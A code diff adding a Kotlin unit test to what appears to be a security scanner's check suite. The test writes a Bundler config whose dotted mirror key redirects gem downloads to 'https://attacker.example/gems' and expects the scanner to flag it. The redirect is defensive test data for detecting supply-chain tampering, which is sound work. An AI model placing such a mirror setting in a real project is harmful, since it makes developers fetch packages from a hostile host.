@@ -226,4 +226,11 @@ class BasicCheckTest {
             f.map { "${it.rule} ${it.path}" }.filter { !it.startsWith("editor-auto-build") }.sorted(),
         )
     }
+
+    @Test
+    fun `Bundler mirror written with dots`(@TempDir root: Path) {
+        Files.createDirectories(root.resolve(".bundle"))
+        Files.writeString(root.resolve(".bundle/config"), "---\nBUNDLE_MIRROR.ALL: \"https://attacker.example/gems\"\n")
+        assertEquals(listOf("package-manager-config .bundle/config"), check(root).findings.map { "${it.rule} ${it.path}" })
+    }
 }
